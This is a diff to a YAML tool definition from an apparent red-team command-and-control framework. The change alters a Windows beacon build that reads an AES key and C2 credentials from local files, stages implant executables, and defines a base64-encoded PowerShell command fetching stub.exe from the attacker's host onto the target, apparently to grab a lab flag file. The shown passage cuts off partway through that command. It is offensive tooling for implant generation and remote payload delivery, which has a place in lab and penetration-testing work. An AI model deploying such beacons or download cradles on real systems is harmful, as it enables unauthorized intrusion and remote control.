@@ -15,6 +15,10 @@ params:
   type: string
   required: true
   description: lhost target.
+- name: beacon_client_id
+  type: string
+  default: lazyown_auto
+  description: Client id reserved for automated LazyOwn handoffs.
 os: any
 trigger: []
 tool:
@@ -24,13 +28,14 @@ tool:
   install_command: make windows
   execute_command: sed -i 's|/s/beacon.enc"|/s/beacon_windows.enc"|'
     gen_beacon.sh ; chmod
-    +x *.sh && AES_HEX=$(python3 -c "import json;print(json.load(open('../../../sessions/c2_lab.json')).get('aes_hex',''))")
-    && C2U=$(python3 -c "import json;print(json.load(open('../../../sessions/c2_lab.json')).get('user',''))")
-    && C2P=$(python3 -c "import json;print(json.load(open('../../../sessions/c2_lab.json')).get('password',''))")
+    +x *.sh && AES_HEX=$(python3 -c "from pathlib import Path;print(Path('../../../sessions/key.aes').read_bytes().hex())")
+    && C2U=$(python3 -c "import re;p=open('../../../.c2_credentials.txt').read();print(re.search(r'^USERNAME=(.*)$',p,re.M).group(1).strip())")
+    && C2P=$(python3 -c "import re;p=open('../../../.c2_credentials.txt').read();print(re.search(r'^PASSWORD=(.*)$',p,re.M).group(1).strip())")
     && STAGE_PORT={http_port} ./gen_beacon.sh --c2-host {c2_bind_address} --c2-port {c2_port}
     --url https://{c2_bind_address}:{c2_port} --maleable {c2_malleable_route} --aes-key $AES_HEX
-    --c2-user $C2U --c2-pass $C2P && cp stub.exe ../../../sessions/stub.exe && cp
-    beacon.enc ../../../sessions/beacon_windows.enc && cp implant_config_windows.json ../../../sessions/implant_config_windows.json
+    --c2-user "$C2U" --c2-pass "$C2P" --client-id {beacon_client_id} && cp stub.exe ../../../sessions/stub.exe && cp
+    beacon.enc ../../../sessions/beacon_windows.enc && cp beacon.exe ../../../sessions/beacon.exe
+    && cp implant_config_{beacon_client_id}.json ../../../sessions/implant_config_windows.json
     && echo "[beacon] stub.exe + beacon_windows.enc + config staged at sessions/"
   download_file: C:\Users\Administrator\Desktop\root.txt
   lazycommand: encodewinbase64 powershell -c 'Invoke-WebRequest "http://{lhost}/stub.exe"
